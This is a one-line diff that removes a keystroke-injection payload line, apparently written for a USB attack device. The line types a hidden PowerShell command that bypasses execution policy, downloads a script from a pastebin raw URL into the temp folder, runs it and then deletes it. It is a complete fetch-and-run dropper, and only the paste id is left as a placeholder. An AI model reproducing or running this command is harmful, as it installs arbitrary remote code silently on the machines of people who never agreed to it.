@@ -1,1 +1,0 @@
-STRING powershell -w h -NoP -NonI -Exec Bypass "$e=$env:TMP+'\ex.ps1';iwr https://pastebin.com/raw/<paste_id> -O $e;iex $e;rm $e"
